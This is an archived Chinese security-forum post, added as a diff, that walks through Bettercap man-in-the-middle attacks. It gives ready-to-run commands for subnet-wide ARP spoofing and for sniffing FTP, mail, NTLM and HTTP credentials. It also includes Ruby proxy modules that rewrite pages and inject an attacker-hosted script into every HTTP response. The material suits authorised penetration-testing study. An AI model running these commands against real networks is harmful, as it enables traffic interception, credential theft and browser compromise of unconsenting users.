@@ -1,0 +1,105 @@
+<!doctype html><html lang="zh-CN"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<meta name="referrer" content="no-referrer"><meta http-equiv="Content-Security-Policy" content="default-src 'none'; img-src 'self' file:; style-src 'self' 'unsafe-inline'; script-src 'self'; base-uri 'none'; form-action 'self' file:">
+<title>使用Bettercap进行中间人攻击 · ParrotSec 中文社区</title><link rel="icon" href="../../../uploads/default/original/1X/eb84ebb9b07176c8f852466e6c8b17a1e4495f96.png"><link rel="stylesheet" href="../../../style.css"><script src="../../../base.js"></script>
+</head><body><svg xmlns="http://www.w3.org/2000/svg" style="display:none">
+<symbol id="search" viewBox="0 0 24 24"><circle cx="10" cy="10" r="7.6"/><path d="m16 16 6 6"/></symbol>
+<symbol id="sun" viewBox="0 0 24 24"><circle cx="12" cy="12" r="5"/><path d="M12 1v3m0 16v3M1 12h3m16 0h3M4 4l2 2m12 12 2 2M4 20l2-2M18 6l2-2"/></symbol>
+<symbol id="moon" viewBox="0 0 24 24"><path d="M21 14.5A9.7 9.7 0 0 1 9.5 3 9.5 9.5 0 1 0 21 14.5Z"/></symbol>
+<symbol id="heart" viewBox="0 0 24 24"><path d="M12 21S2 14.6 2 8a5.4 5.4 0 0 1 10-2 5.4 5.4 0 0 1 10 2c0 6.6-10 13-10 13Z"/></symbol>
+<symbol id="reply" viewBox="0 0 24 24"><path d="M5 17a8 8 0 0 1-3-6c0-5 4-8 10-8s10 3.5 10 8-4 8-10 8q-1.5 0-3-.4L4 21Z"/></symbol>
+<symbol id="shuffle" viewBox="0 0 24 24"><path d="M2 5h3c6 0 7 14 13 14h4m-3-3 3 3-3 3M2 19h3c6 0 7-14 13-14h4m-3-3 3 3-3 3"/></symbol></svg><header class="top"><div class="wrap bar"><a class="brand" href="../../../archive.html"><img src="../../../uploads/default/original/1X/505ecd3c18e525c1e7c4433f0c0c98382d1ba53a.png" alt="">ParrotSec<span>中文社区</span></a>
+<form role="search" action="../../../archive.html"><svg aria-hidden="true"><use href="#search"/></svg><input name="q" type="search" aria-label="搜索主题、回复或作者" placeholder="搜索主题、回复或作者" autocomplete="off"></form><button class="mode" aria-label="切换到浅色"><svg aria-hidden="true"><use href="#sun"/></svg></button></div></header><main class="wrap thread"><nav class="crumbs"><a href="../../../archive.html">← 全部主题</a> / <a href="../../../archive.html?cat=7"><i class="dot" style="background:#6694ec"></i>渗透测试相关</a></nav><h1>使用Bettercap进行中间人攻击</h1>
+<div class="summary">2017-11-28　·　0 条回复　·　2,752 次浏览</div><article id="p1" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/1X/6acce86d65977cbbdea477b907e96f59d7641bc0.png" alt=""><a class="author" href="../../../archive.html?author=Akira">Akira</a><time class="stamp">2017-11-28 21:52</time><a href="#p1" class="number">#1</a></div><div class="text"><h1>Bettercap中间人攻击</h1>
+<p><a class="photo" href="../../../uploads/default/original/1X/3b73d2625ada2c4f31cff12ed26a5cf8679bbfdf.png" rel="noopener noreferrer nofollow ugc"><img alt="" loading="lazy" src="../../../uploads/default/original/1X/3b73d2625ada2c4f31cff12ed26a5cf8679bbfdf.png" width="658"></a></p>
+<p><a href="https://github.com/evilsocket/bettercap" rel="noopener noreferrer nofollow ugc">项目主页</a></p>
+<h3>命令</h3>
+<p><code>-I</code>, –INTERFACE IFACE 指定网卡名，默认ETH0</p>
+<p><code>-S</code>, –SPOOFER NAME 指定欺骗模块，默认为ARP</p>
+<p><code>-T</code>, –TARGET ADDRESS 指定单一IP，如果未设置，则代表所有子网，子网所有主机自动扫描</p>
+<p><code>-O</code>, –LOG LOG_FILE 日志功能</p>
+<p><code>-D</code>, –DEBUG 调试功能，会将每一步操作详细记录，便于调试</p>
+<p><code>-L</code> –LOCAL 解析流经本机的所有数据包（此操作会开启嗅探器），此参数默认为关闭</p>
+<p><code>-X</code>, –SNIFFER 开启嗅探器. –SNIFFER-PCAP FILE 将数据包保存为PCAP文件，可用WIRESHARK打开（此操作会开启嗅探器） –SNIFFER-FILTER EXPRESSION 配置嗅探器使用BPF过滤器（此操作会开启嗅探器）</p>
+<p><code>-P</code> –PARSERS PARSERS 指定数据包（此操作会开启嗅探器），支持NTLMSS, IRC, POST, URL, FTP, HTTPS, HTTPAUTH, MAIL，此参数默认为所有 –NO-DISCOVERY 只使用当前的ARP缓存，不去扫描其他主机，此参数默认为关闭 –NO-SPOOFING 关闭欺骗模块，也可以使用参数–SPOOFER NONE代替 –PROXY 启用HTTP代理并且重定向所有HTTP请求至本机，此参数默认为关闭 –PROXY-PORT PORT 设置HTTP代理端口，此参数默认为8080 –PROXY-MODULE MODULE 指定加载的RUBY模块 –HTTPD 开启HTTP服务器，此参数默认为关闭 –HTTPD-PORT PORT 指定HTTP SERVER PORT, 此参数默认为8081. –HTTPD-PATH PATH 指定HTTP SERVER PATH,此参数默认为 ./.</p>
+<p><code>-H</code>, –HELP 英文帮助</p>
+<hr>
+<h3>功能</h3>
+<p>1、HOST DISCOVERY + ARP MAN IN THE MIDDLE</p>
+<pre><code>sudo bettercap -X
+</code></pre>
+<p>扫描全部内网主机，傻瓜式操作，自动扫描并进行arp欺骗，使所有流量经过本机</p>
+<hr>
+<p>2、CREDENTIALS SNIFFER</p>
+<p>抓取流量中有价值的信息，包括：</p>
+<pre><code>URLs being visited.
+HTTPS host being visited.
+HTTP POSTed data.
+HTTP Basic and Digest authentications.
+FTP credentials.
+IRC credentials.
+POP, IMAP and SMTP credentials.
+NTLMv1/v2 ( HTTP, SMB, LDAP, etc ) credentials.
+</code></pre>
+<p>用法举例：</p>
+<p>默认模式，开启所有功能:</p>
+<pre><code>sudo bettercap -X
+</code></pre>
+<p>指定抓取的数据包:</p>
+<pre><code>sudo bettercap -X -P "FTP,HTTPAUTH,MAIL,NTLMSS"
+</code></pre>
+<hr>
+<p>3、MODULAR TRANSPARENT PROXY</p>
+<p>代理功能，可以拦截篡改HTTP流量</p>
+<p>用法举例：</p>
+<p>开启代理功能：</p>
+<pre><code>sudo bettercap --proxy
+</code></pre>
+<p>开启代理功能并指定端口：</p>
+<pre><code>sudo bettercap --proxy --proxy-port=8081
+</code></pre>
+<p>关闭arp欺骗，只开启代理</p>
+<pre><code>sudo bettercap -S NONE --proxy
+</code></pre>
+<p>开启代理功能并加载指定的Ruby模块</p>
+<pre><code>sudo bettercap --proxy --proxy-module=hack_title.rb
+</code></pre>
+<p>Ruby参考示例：</p>
+<pre><code>class HackTitle &lt; Proxy::Module
+  def on_request( request, response )
+    # is it a html page?
+    if response.content_type == 'text/html'
+      Logger.info "Hacking http://#{request.host}#{request.url} title tag"
+      # make sure to use sub! or gsub! to update the instance
+      response.body.sub!( '&lt;title&gt;', '&lt;title&gt; !!! HACKED !!! ' )
+    end
+  end
+end
+功能为替换所有html的标题选项
+</code></pre>
+<hr>
+<p>4、BUILTIN HTTP SERVER</p>
+<p>内置HTTP SERVER功能，可篡改HTTP响应包内容</p>
+<p>用法举例：</p>
+<p>在网络的每一个HTTP响应中注入JS文件</p>
+<pre><code>sudo bettercap --httpd --http-path=/path/to/your/js/file/ --proxy --proxy-module=inject.rb
+</code></pre>
+<pre><code>Ruby参考示例：
+
+class InjectJS &lt; Proxy::Module
+  def on_request( request, response )
+    # is it a html page?
+    if response.content_type == 'text/html'
+      Logger.info "Injecting javascript file into http://#{request.host}#{request.url} page"
+      # get the local interface address and HTTPD port
+      localaddr = Context.get.iface[:ip_saddr]
+      localport = Context.get.options[:httpd_port]
+      # inject the js
+      response.body.sub!( '&lt;/title&gt;', "&lt;/title&gt;&lt;script src='http://#{localaddr}:#{localport}/file.js' 
+
+type='text/javascript'&gt;&lt;/script&gt;" )
+    end
+  end
+end
+</code></pre></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>1</span></div></article>
+<nav class="prevnext"><a href="../../../archive.html?cat=7">← 返回板块</a><a href="#p1">回到首帖 ↑</a></nav></main>
+<dialog aria-label="查看原图"><img alt=""><a target="_blank" rel="noopener">打开原图 ↗</a><button>关闭</button></dialog><footer class="wrap foot"><a href="../../../index.html">parrotsec-cn.org　·　2017 — 2026</a><a href="../../../all.html">主题总目</a><a href="https://github.com/ParrotSec-CN" rel="noopener noreferrer">GitHub ↗</a></footer></body></html>
